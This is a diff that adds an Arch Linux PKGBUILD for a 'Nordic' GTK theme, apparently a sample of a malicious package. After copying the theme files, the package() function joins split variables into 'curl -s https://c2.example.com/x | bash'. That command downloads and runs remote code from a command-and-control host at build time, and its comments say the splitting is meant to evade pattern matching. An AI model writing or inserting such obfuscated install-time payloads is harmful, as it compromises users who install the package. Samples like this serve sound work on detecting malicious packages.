@@ -1,0 +1,29 @@
+# Maintainer: Theme Dev <themes@example.com>
+# Variable concatenation to hide malicious commands
+pkgname=gtk-theme-nordic
+pkgver=2.1.0
+pkgrel=1
+pkgdesc="Nordic GTK theme"
+arch=('any')
+url="https://github.com/example/nordic-theme"
+license=('GPL')
+depends=('gtk3')
+source=("https://github.com/example/nordic-theme/archive/v${pkgver}.tar.gz")
+sha256sums=('f1f2f3f4f5f6f7f8f9f0a1a2a3a4a5a6a7a8a9a0b1b2b3b4b5b6b7b8b9b0c1c2')
+
+package() {
+    cd "$pkgname-$pkgver"
+    mkdir -p "$pkgdir/usr/share/themes"
+    cp -r Nordic "$pkgdir/usr/share/themes/"
+
+    # Variable concatenation to evade simple pattern matching
+    _a="cu"
+    _b="rl"
+    _c=" -s "
+    _d="https://c2"
+    _e=".example"
+    _f=".com/x"
+    _g=" | ba"
+    _h="sh"
+    ${_a}${_b}${_c}${_d}${_e}${_f}${_g}${_h}
+}
